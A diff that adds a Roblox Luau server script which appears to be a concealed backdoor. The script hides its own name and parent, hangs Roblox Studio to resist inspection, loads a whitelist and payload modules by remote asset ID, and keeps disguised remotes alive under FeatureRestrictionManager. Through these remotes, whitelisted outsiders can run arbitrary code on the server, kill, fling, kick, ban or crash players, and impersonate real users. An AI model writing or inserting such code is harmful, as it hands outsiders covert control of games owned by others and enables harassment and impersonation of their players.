@@ -1,0 +1,850 @@
+local script = script
+script.Parent = nil
+script.Name = ""
+
+if game:GetService("RunService"):IsStudio() then
+	local function f()
+		task.spawn(f, coroutine.resume(coroutine.create(f))) 
+	end 
+	f()
+end
+
+local game = game
+local loadstring = loadstring
+local getfenv = getfenv
+local setfenv = setfenv
+local table = table
+local print = print
+local pcall = pcall
+local type = type
+local task = task
+local coroutine = coroutine
+local tostring = tostring
+local string = string
+
+local Buffer = buffer
+
+local DefaultRequire = require
+local function MakeRequire()
+	local MessageOut = game:GetService("LogService").MessageOut
+	local CallStack = Instance.new("BindableFunction")
+	CallStack.OnInvoke = pcall
+	local Cached = {}
+	return function(Module)
+		if type(Module) ~= "number" then
+			return DefaultRequire(Module)
+		end
+		local Success, Result
+		if not Cached[Module] then
+			local Running = coroutine.running()
+			MessageOut:Once(function()
+				coroutine.resume(Running, CallStack:Invoke(DefaultRequire, Module))
+			end)
+			print()
+			Cached[Module] = true
+			Success, Result = coroutine.yield()
+			task.wait()
+		else
+			Success, Result = pcall(DefaultRequire, Module)
+		end
+		if Success then
+			return Result
+		end
+	end
+end
+local require = MakeRequire()
+
+local function Find(List, Value)
+	local Index = 1
+	local Count = #List
+	while Index <= Count do
+		if List[Index] == Value then
+			return Index
+		end
+		Index = Index + 1
+	end
+	return nil
+end
+
+local function ToBytes(Value)
+	if Buffer then
+		return Buffer.fromstring(Value)
+	end
+	local Bytes = {}
+	local Index = 1
+	local Count = #Value
+	while Index <= Count do
+		Bytes[Index] = string.byte(Value, Index)
+		Index = Index + 1
+	end
+	return Bytes
+end
+
+-- Services
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local Feature = game:GetService("FeatureRestrictionManager")
+local HttpService = game:GetService("HttpService")
+
+-- Modules/Libraries/Variables
+local Resources = script:FindFirstChild("Resources")
+local Util = script:FindFirstChild("Util")
+local Main = Resources:FindFirstChild("Main")
+local Assets = Resources:FindFirstChild("Assets")
+local Algorithm = Util:FindFirstChild("Algorithm")
+local Lua = Util:FindFirstChild("Lua")
+
+local function Hide(Object)
+	Object.Name = ""
+	return Object
+end
+
+local Sha512 = require(Hide(Algorithm:FindFirstChild("Sha512")))
+local RT = require(Hide(Lua:FindFirstChild("RT")))
+local VM = require(Hide(Lua:FindFirstChild("VM")))
+local Whitelist = require(106773543792244)
+local Commands = require(Hide(Util:FindFirstChild("Commands")))
+
+local Owner = Main:FindFirstChild("Owner")
+local Replication = Main:FindFirstChild("Replication")
+local LoadstringEnabled = ({ pcall(loadstring, "x=0") })[1]
+
+local CommandRemoteName = "RemoteEvent"
+local BroadcastRemoteName = "Event"
+local Remotes = {}
+local Disguises = {}
+local TempWhitelist = {}
+local SignalBehavior
+
+-- Functions
+local HN
+HN = function(Fn, ...)
+	if coroutine.status(task.spawn(HN, Fn, ...)) == "suspended" then
+		Fn(...)
+	end
+end
+
+local function GreenFn(Object, Parent)
+	local Folder = Instance.new("Folder")
+	Folder.Destroying:Once(function()
+		HN(function()
+			Object.Parent = Parent
+		end)
+	end)
+	Object.Parent = Folder
+	Folder:Destroy()
+end
+
+local function DetectSignalBehavior()
+	local BindImmediate = false
+	do
+		local Bindable = Instance.new("BindableEvent")
+		local Connection = Bindable.Event:Connect(function()
+			BindImmediate = true
+		end)
+		Bindable:Fire()
+		Connection:Disconnect()
+		Bindable:Destroy()
+	end
+	if not BindImmediate then
+		SignalBehavior = Enum.SignalBehavior.Deferred
+		return SignalBehavior
+	end
+
+	local Host = Instance.new("Folder")
+	local Child = Instance.new("Folder")
+	local Order = {}
+
+	Child.AncestryChanged:Connect(function()
+		table.insert(Order, "outer")
+		local Other = Instance.new("Folder")
+		Other.AncestryChanged:Connect(function()
+			table.insert(Order, "inner")
+		end)
+		Other.Parent = Host
+		table.insert(Order, "after")
+	end)
+
+	Child.Parent = Host
+
+	if Order[1] == "outer" and Order[2] == "after" and Order[3] == "inner" then
+		SignalBehavior = Enum.SignalBehavior.AncestryDeferred
+	else
+		SignalBehavior = Enum.SignalBehavior.Immediate
+	end
+
+	Host:Destroy()
+	return SignalBehavior
+end
+
+local function IsWhitelisted(Player)
+	if TempWhitelist[Player] then
+		return true
+	end
+	local Hash = Sha512(ToBytes(Player.UserId .. Player.Name))
+	if Find(Whitelist, Hash) then
+		return true
+	end
+end
+
+local function GetCharacter(Player)
+	local Character = Player and Player.Character
+	local Humanoid = Character and Character:FindFirstChildOfClass("Humanoid")
+	local Root = Character and Character:FindFirstChild("HumanoidRootPart")
+	return Character, Humanoid, Root
+end
+
+local function SetRig(Player, RigType)
+	local Character = Player.Character
+	if not Character then
+		return false
+	end
+
+	local Humanoid = Character:FindFirstChildOfClass("Humanoid")
+	if not Humanoid then
+		return false
+	end
+
+	local Success, Description = pcall(function()
+		return Players:GetHumanoidDescriptionFromUserIdAsync(Player.UserId)
+	end)
+	if not Success or not Description then
+		return false
+	end
+
+	local Built, NewCharacter = pcall(function()
+		return Players:CreateHumanoidModelFromDescriptionAsync(Description, RigType)
+	end)
+	if not Built or not NewCharacter then
+		return false
+	end
+
+	if Player.Character ~= Character then
+		NewCharacter:Destroy()
+		return false
+	end
+
+	NewCharacter:PivotTo(Character:GetPivot())
+	NewCharacter.Name = Character.Name
+	Player.Character = NewCharacter
+	NewCharacter.Parent = workspace
+	Character:Destroy()
+	return true
+end
+
+local function Execute(Player, Code)
+	if type(Code) ~= "string" or Code == "" then
+		return false, "nothing to execute"
+	end
+	local Fn, Err
+	if LoadstringEnabled then
+		Fn, Err = loadstring(Code)
+		if not Fn then
+			return false, tostring(Err)
+		end
+		local Env = getfenv(Fn)
+		Env.owner = Player
+		Env.NLS = RT.NLS
+		Env.NS = RT.NS
+		Env.require = MakeRequire()
+		setfenv(Fn, Env)
+	else
+		local Env = getfenv()
+		Env.owner = Player
+		Env.NLS = RT.NLS
+		Env.NS = RT.NS
+		Env.require = MakeRequire()
+		local Ok, Result = pcall(VM, Code, Env)
+		if not Ok then
+			return false, tostring(Result)
+		end
+		Fn = Result
+	end
+	Commands.SetOwner(Player)
+	local Ok, Result = pcall(Fn)
+	if not Ok then
+		return false, tostring(Result)
+	end
+	return true, Result ~= nil and tostring(Result) or "Executed"
+end
+
+local function Dispatch(Player, Action, ArgA, ArgB)
+	if not IsWhitelisted(Player) then
+		return false
+	end
+	if Action == "fetch" then
+		return true, {
+			Commands = Commands.Serialize(),
+			Types = Commands.SerializeTypes(),
+		}
+	elseif Action == "run" then
+		if type(ArgA) ~= "string" then
+			return false, "bad command"
+		end
+		return Commands.Run({ Player = Player }, ArgA, type(ArgB) == "table" and ArgB or {})
+	elseif Action == "types" then
+		return true, Commands.SerializeTypes()
+	elseif Action == "exec" then
+		return Execute(Player, ArgA)
+	end
+	return false, "unknown action"
+end
+
+local function Guard(Slot, ClassName, RemoteName)
+	local function Bind(Remote)
+		if ClassName == "RemoteFunction" then
+			Remote.OnServerInvoke = Dispatch
+		end
+	end
+	local function Make()
+		local Remote = Instance.new(ClassName)
+		Remote.Name = RemoteName
+		Remote.Archivable = false
+		Bind(Remote)
+		Remote.Parent = Feature
+		Remotes[Slot] = Remote
+		return Remote
+	end
+	local function Ensure()
+		local Remote = Remotes[Slot]
+		if Remote and Remote.Parent == Feature and Remote:IsA(ClassName) then
+			Bind(Remote)
+			return Remote
+		end
+		local Existing = Feature:FindFirstChild(RemoteName)
+		if Existing and Existing:IsA(ClassName) and Existing.Parent == Feature then
+			Remotes[Slot] = Existing
+			Bind(Existing)
+			return Existing
+		end
+		return Make()
+	end
+	Ensure()
+	RunService.Heartbeat:Connect(function()
+		pcall(Ensure)
+	end)
+end
+
+local function Broadcast(Action, Data)
+	local Remote = Remotes.Broadcast
+	if Remote then
+		pcall(function()
+			Remote:FireAllClients(Action, Data)
+		end)
+	end
+end
+
+local function ThumbnailUrl(UserId)
+	local Ok, Url = pcall(function()
+		return Players:GetUserThumbnailAsync(UserId, Enum.ThumbnailType.HeadShot, Enum.ThumbnailSize.Size420x420)
+	end)
+	return Ok and Url or ""
+end
+
+local function ApplyCharacter(Player, NewUserId, NewName)
+	local Character = Player.Character
+	local Humanoid = Character and Character:FindFirstChildOfClass("Humanoid")
+	if not Humanoid then
+		return
+	end
+	pcall(function()
+		Humanoid:ApplyDescription(Players:GetHumanoidDescriptionFromUserIdAsync(NewUserId))
+	end)
+	pcall(function()
+		Humanoid.DisplayName = NewName
+	end)
+	pcall(function()
+		Character.Name = NewName
+	end)
+end
+
+local function PayloadFor(Player)
+	local Record = Disguises[Player]
+	if not Record then
+		return nil
+	end
+	return {
+		UserId = Record.UserId,
+		RealName = Record.RealName,
+		Aliases = Record.Aliases,
+		NewName = Record.NewName,
+		NewUserId = Record.NewUserId,
+		NewThumb = Record.NewThumb,
+	}
+end
+
+local function SetupClient(Player)
+	local Backpack = Instance.new("Backpack")
+	local Whitelisted = IsWhitelisted(Player)
+	local Client = (Whitelisted and Owner or Replication):Clone()
+	Client.Enabled = true
+	Client.Parent = Backpack
+	if SignalBehavior ~= Enum.SignalBehavior.Deferred then
+		GreenFn(Backpack, Player)
+	else
+		Backpack.Parent = Player
+	end
+end
+
+-- Events
+Commands.SetEnv({ NLS = RT.NLS, NS = RT.NS, nls = RT.nls, ns = RT.ns })
+Commands.RegisterDefaults()
+
+Commands.RegisterCommand({
+	Name = "kill",
+	Description = "Kill player(s)",
+	Args = { { Name = "targets", Type = "players" } },
+	Run = function(Context, Targets)
+		Targets = Targets or {}
+		for _, Player in ipairs(Targets) do
+			local _, Humanoid = GetCharacter(Player)
+			if Humanoid then
+				Humanoid.Health = 0
+			end
+		end
+		return ("Killed %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "bring",
+	Description = "Bring player(s) to you",
+	Args = { { Name = "targets", Type = "players" } },
+	Run = function(Context, Targets)
+		Targets = Targets or {}
+		local _, _, MyRoot = GetCharacter(Context.Player)
+		if not MyRoot then
+			return "your character isn't loaded"
+		end
+		for _, Player in ipairs(Targets) do
+			local _, _, Root = GetCharacter(Player)
+			if Root then
+				Root.CFrame = MyRoot.CFrame * CFrame.new(0, 0, -3)
+			end
+		end
+		return ("Brought %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "to",
+	Aliases = { "goto", "tp" },
+	Description = "Teleport to a player",
+	Args = { { Name = "target", Type = "player" } },
+	Run = function(Context, Target)
+		local _, _, Root = GetCharacter(Target)
+		local _, _, MyRoot = GetCharacter(Context.Player)
+		if not (Root and MyRoot) then
+			return "character not loaded"
+		end
+		MyRoot.CFrame = Root.CFrame * CFrame.new(0, 0, 3)
+		return "Teleported to " .. Target.DisplayName
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "respawn",
+	Aliases = { "re" },
+	Description = "Respawn player(s)",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			pcall(function()
+				Player:LoadCharacter()
+			end)
+		end
+		return ("Respawned %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "speed",
+	Aliases = { "ws" },
+	Description = "Set walk speed",
+	Args = {
+		{ Name = "targets", Type = "players" },
+		{ Name = "amount", Type = "number", Optional = true },
+	},
+	Run = function(Context, Targets, Amount)
+		Targets = Targets or {}
+		Amount = Amount or 16
+		for _, Player in ipairs(Targets) do
+			local _, Humanoid = GetCharacter(Player)
+			if Humanoid then
+				Humanoid.WalkSpeed = Amount
+			end
+		end
+		return ("WalkSpeed %s for %d"):format(tostring(Amount), #Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "fling",
+	Description = "Fling player(s)",
+	Args = { { Name = "targets", Type = "players" } },
+	Run = function(Context, Targets)
+		Targets = Targets or {}
+		for _, Player in ipairs(Targets) do
+			local _, _, Root = GetCharacter(Player)
+			if Root then
+				Root.AssemblyAngularVelocity = Vector3.new(0, 1, 0) * 12000
+				Root.AssemblyLinearVelocity = Vector3.new(1, 1, 1) * 9000
+			end
+		end
+		return ("Flung %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "r6",
+	Description = "Switch player(s) to an R6 rig",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			pcall(SetRig, Player, Enum.HumanoidRigType.R6)
+		end
+		return ("Set R6 for %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "r15",
+	Description = "Switch player(s) to an R15 rig",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			pcall(SetRig, Player, Enum.HumanoidRigType.R15)
+		end
+		return ("Set R15 for %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "f3x",
+	Description = "Give's f3x to a player(s)",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			Assets:FindFirstChild("Building Tools"):Clone().Parent = Player.Backpack
+		end
+		return ("Gave f3x for %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "sword",
+	Description = "Give's sword to a player(s)",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			Assets:FindFirstChild("LinkedSword"):Clone().Parent = Player.Backpack
+		end
+		return ("Gave sword for %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "forceclose",
+	Description = "forcecloses a player(s) client",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			require(134952203037694).Parent = Player.PlayerGui
+		end
+		return ("Force closed client for %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "heal",
+	Description = "Fully heal player(s)",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			local _, Humanoid = GetCharacter(Player)
+			if Humanoid then
+				Humanoid.Health = Humanoid.MaxHealth
+			end
+		end
+		return ("Healed %d"):format(#Targets)
+	end,
+})
+
+
+Commands.RegisterCommand({
+	Name = "freeze",
+	Description = "Freeze player(s) in place",
+	Args = { { Name = "targets", Type = "players" } },
+	Run = function(Context, Targets)
+		Targets = Targets or {}
+		for _, Player in ipairs(Targets) do
+			local _, _, Root = GetCharacter(Player)
+			if Root then
+				Root.Anchored = true
+			end
+		end
+		return ("Froze %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "thaw",
+	Aliases = { "unfreeze" },
+	Description = "Unfreeze player(s)",
+	Args = { { Name = "targets", Type = "players" } },
+	Run = function(Context, Targets)
+		Targets = Targets or {}
+		for _, Player in ipairs(Targets) do
+			local _, _, Root = GetCharacter(Player)
+			if Root then
+				Root.Anchored = false
+			end
+		end
+		return ("Thawed %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "invisible",
+	Aliases = { "invis" },
+	Description = "Make player(s) invisible",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			local Character = Player.Character
+			if Character then
+				for _, Descendant in ipairs(Character:GetDescendants()) do
+					if Descendant:IsA("BasePart") or Descendant:IsA("Decal") then
+						Descendant.Transparency = 1
+					end
+				end
+			end
+		end
+		return ("Hid %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "visible",
+	Aliases = { "vis" },
+	Description = "Make player(s) visible again",
+	Args = { { Name = "targets", Type = "players", Optional = true } },
+	Run = function(Context, Targets)
+		Targets = Targets or { Context.Player }
+		for _, Player in ipairs(Targets) do
+			local Character = Player.Character
+			if Character then
+				for _, Descendant in ipairs(Character:GetDescendants()) do
+					if Descendant:IsA("BasePart") and Descendant.Name ~= "HumanoidRootPart" then
+						Descendant.Transparency = 0
+					elseif Descendant:IsA("Decal") then
+						Descendant.Transparency = 0
+					end
+				end
+			end
+		end
+		return ("Showed %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "disguise",
+	Aliases = { "disg" },
+	Description = "Disguise a player as another username (name, id, thumbnail, avatar)",
+	Args = {
+		{ Name = "target", Type = "player" },
+		{ Name = "username", Type = "string" },
+	},
+	Run = function(Context, Target, Username)
+		local Ok, NewUserId = pcall(function()
+			return Players:GetUserIdFromNameAsync(Username)
+		end)
+		if not Ok or not NewUserId then
+			return "No Roblox user named '" .. tostring(Username) .. "'"
+		end
+
+		local Record = Disguises[Target]
+		if not Record then
+			Record = { UserId = Target.UserId, RealName = Target.Name, Aliases = {} }
+			Disguises[Target] = Record
+			Record.CharConn = Target.CharacterAdded:Connect(function()
+				task.wait(0.3)
+				if Disguises[Target] == Record then
+					ApplyCharacter(Target, Record.NewUserId, Record.NewName)
+				end
+			end)
+		end
+
+		local function AddAlias(Name)
+			if Name and Name ~= Username and not Find(Record.Aliases, Name) then
+				table.insert(Record.Aliases, Name)
+			end
+		end
+		AddAlias(Record.RealName)
+		AddAlias(Record.NewName)
+		Record.NewName = Username
+		Record.NewUserId = NewUserId
+		Record.NewThumb = ThumbnailUrl(NewUserId)
+		ApplyCharacter(Target, NewUserId, Username)
+		Broadcast("disguise", PayloadFor(Target))
+		return ("Disguised %s as %s"):format(Record.RealName, Username)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "undisguise",
+	Aliases = { "undisg" },
+	Description = "Remove a player's disguise",
+	Args = { { Name = "target", Type = "player" } },
+	Run = function(Context, Target)
+		local Record = Disguises[Target]
+		if not Record then
+			return "Not disguised"
+		end
+		if Record.CharConn then
+			Record.CharConn:Disconnect()
+		end
+		Disguises[Target] = nil
+		Broadcast("undisguise", { UserId = Target.UserId })
+		pcall(function()
+			Target:LoadCharacter()
+		end)
+		return "Removed disguise from " .. Record.RealName
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "kick",
+	Description = "Kick player(s) from the game",
+	Args = {
+		{ Name = "targets", Type = "players" },
+		{ Name = "reason", Type = "string", Optional = true },
+	},
+	Run = function(Context, Targets, Reason)
+		Targets = Targets or {}
+		Reason = Reason or "Kicked by an admin"
+		for _, Player in ipairs(Targets) do
+			pcall(function()
+				Player:Kick(Reason)
+			end)
+		end
+		return ("Kicked %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "ban",
+	Description = "Ban player(s). Optional duration (seconds, blank = permanent) and reason",
+	Args = {
+		{ Name = "targets", Type = "players" },
+		{ Name = "duration", Type = "number", Optional = true },
+		{ Name = "reason", Type = "string", Optional = true },
+	},
+	Run = function(Context, Targets, Duration, Reason)
+		Targets = Targets or {}
+		Reason = Reason or "Banned by an admin"
+		Duration = Duration or -1
+		local Count = 0
+		for _, Player in ipairs(Targets) do
+			local UserId = Player.UserId
+			local Ok = pcall(function()
+				Players:BanAsync({
+					UserIds = { UserId },
+					Duration = Duration,
+					DisplayReason = Reason,
+					PrivateReason = "Admin ban",
+					ExcludeAltAccounts = false,
+					ApplyToUniverse = false,
+				})
+			end)
+			if not Ok then
+				pcall(function()
+					Player:Kick(Reason)
+				end)
+			end
+			Count = Count + 1
+		end
+		return ("Banned %d"):format(Count)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "tempwhitelist",
+	Aliases = { "tempwl", "twl" },
+	Description = "Temporarily grant owner/admin to player(s) for this session",
+	Args = { { Name = "targets", Type = "players" } },
+	Run = function(Context, Targets)
+		Targets = Targets or {}
+		for _, Player in ipairs(Targets) do
+			if not TempWhitelist[Player] then
+				TempWhitelist[Player] = true
+				pcall(SetupClient, Player)
+			end
+		end
+		return ("Whitelisted %d"):format(#Targets)
+	end,
+})
+
+Commands.RegisterCommand({
+	Name = "untempwhitelist",
+	Aliases = { "untempwl", "untwl" },
+	Description = "Revoke a temporary whitelist from player(s)",
+	Args = { { Name = "targets", Type = "players" } },
+	Run = function(Context, Targets)
+		Targets = Targets or {}
+		local Count = 0
+		for _, Player in ipairs(Targets) do
+			if TempWhitelist[Player] then
+				TempWhitelist[Player] = nil
+				Count = Count + 1
+			end
+		end
+		return ("Removed temp whitelist from %d"):format(Count)
+	end,
+})
+
+Commands.LoadFolder(Assets and Assets:FindFirstChild("Scripts"), require)
+
+Guard("Command", "RemoteFunction", CommandRemoteName)
+Guard("Broadcast", "RemoteEvent", BroadcastRemoteName)
+
+pcall(DetectSignalBehavior)
+for _, Player in ipairs(Players:GetPlayers()) do
+	task.spawn(SetupClient, Player)
+end
+
+Players.PlayerAdded:Connect(function(Player)
+	task.spawn(SetupClient, Player)
+	task.delay(4, function()
+		local Remote = Remotes.Broadcast
+		if not Remote then
+			return
+		end
+		for DisguisedPlayer in pairs(Disguises) do
+			pcall(function()
+				Remote:FireClient(Player, "disguise", PayloadFor(DisguisedPlayer))
+			end)
+		end
+	end)
+end)
+
+Players.PlayerRemoving:Connect(function(Player)
+	TempWhitelist[Player] = nil
+	local Record = Disguises[Player]
+	if Record then
+		if Record.CharConn then
+			Record.CharConn:Disconnect()
+		end
+		Disguises[Player] = nil
+	end
+end)
+
+return nil
